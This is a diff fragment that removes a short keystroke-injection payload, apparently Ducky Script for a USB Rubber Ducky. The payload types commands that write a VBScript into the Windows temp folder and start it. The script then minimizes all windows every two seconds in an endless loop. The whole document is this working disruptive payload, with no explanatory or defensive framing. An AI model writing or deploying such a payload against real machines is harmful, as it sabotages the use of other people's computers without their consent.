@@ -1,9 +1,0 @@
-STRING del %tmp%\minimze.vbs
-STRING cd %tmp% && copy con minimze.vbs
-STRING do
-STRING set oShellApp = CreateObject("Shell.Application")
-STRING oShellApp.MinimizeAll
-STRING WScript.Sleep 2000
-STRING loop
-CTRL z
-STRING start minimze.vbs && exit
